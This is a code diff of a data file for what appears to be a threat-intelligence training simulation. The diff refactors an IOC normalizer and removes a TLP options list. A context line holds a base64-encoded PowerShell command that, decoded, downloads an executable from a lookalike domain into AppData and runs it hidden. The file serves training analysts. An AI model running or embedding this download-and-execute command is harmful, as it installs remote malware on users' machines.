@@ -19,34 +19,8 @@
   const PS_ENCODED_CMD =
     'JAB1AD0AJwBoAHQAdABwAHMAOgAvAC8AYwBkAG4ALQBlAHUALQBzAGUAdAB0AGwAZQBtAGUAbgB0AHMALgB0AG8AcAAvAHMAdABhAGcAZQAyAC8AcwB2AGMAXwBoAG8AcwB0AC4AZQB4AGUAJwA7ACQAcAA9ACIAJABlAG4AdgA6AEEAUABQAEQAQQBUAEEAXABNAGkAYwByAG8AcwBvAGYAdABcAHMAdgBjAF8AaABvAHMAdAAuAGUAeABlACIAOwAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApADsAUwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwAgACQAcAAgAC0AVwBpAG4AZABvAHcAUwB0AHkAbABlACAASABpAGQAZABlAG4A';
 
-  /**
-   * Normalizes defanged or URL-wrapped IOCs (IP, domain, or SHA-256 hash).
-   * Handles [.], (.), hxxp://, hxxps://, paths, ports, and whitespace.
-   */
-  function normalizeIndicator(raw) {
-    if (!raw) return '';
-    let s = String(raw).trim();
-    // Strip surrounding quotes/brackets
-    s = s.replace(/^["'`<\s]+|["'`>\s]+$/g, '');
-    // Refang common notations
-    s = s.replace(/hxxps?:\/\//gi, 'http://');
-    s = s.replace(/\[\.\]/g, '.').replace(/\(\.\)/g, '.').replace(/\{\.\}/g, '.');
-    s = s.replace(/\[:\]/g, ':');
-    // If it looks like a URL, extract hostname
-    if (/^https?:\/\//i.test(s)) {
-      s = s.replace(/^https?:\/\//i, '');
-      s = s.split('/')[0];
-    } else if (s.includes('/') && !/^[a-f0-9]{64}$/i.test(s)) {
-      s = s.split('/')[0];
-    }
-    // Strip trailing port (e.g., 91.215.85.142:8443)
-    if (/^[^:]+:\d+$/.test(s)) {
-      s = s.split(':')[0];
-    }
-    // Strip trailing dot on FQDN
-    s = s.replace(/\.$/, '');
-    return s.toLowerCase();
-  }
+  // Shared IOC normalizer (defined in js/os.js, kept aliased on CTIOS.data for compatibility)
+  const normalizeIndicator = CTIOS.normalizeIndicator;
 
   /* ------------------------------------------------------------------------
      1. Mail Client Dataset (Inbox + Raw .eml Headers)
@@ -1561,12 +1535,6 @@
       }
     ],
     recommendedTlp: 'TLP:AMBER',
-    tlpOptions: [
-      { value: 'TLP:CLEAR', label: 'TLP:CLEAR — Unlimited disclosure' },
-      { value: 'TLP:GREEN', label: 'TLP:GREEN — Limited to community' },
-      { value: 'TLP:AMBER', label: 'TLP:AMBER — Limited to organization / need-to-know' },
-      { value: 'TLP:RED', label: 'TLP:RED — Eyes and ears only (named recipients)' }
-    ],
     evaluate: function (draft, normalize, normalizePayload) {
       const items = [];
 
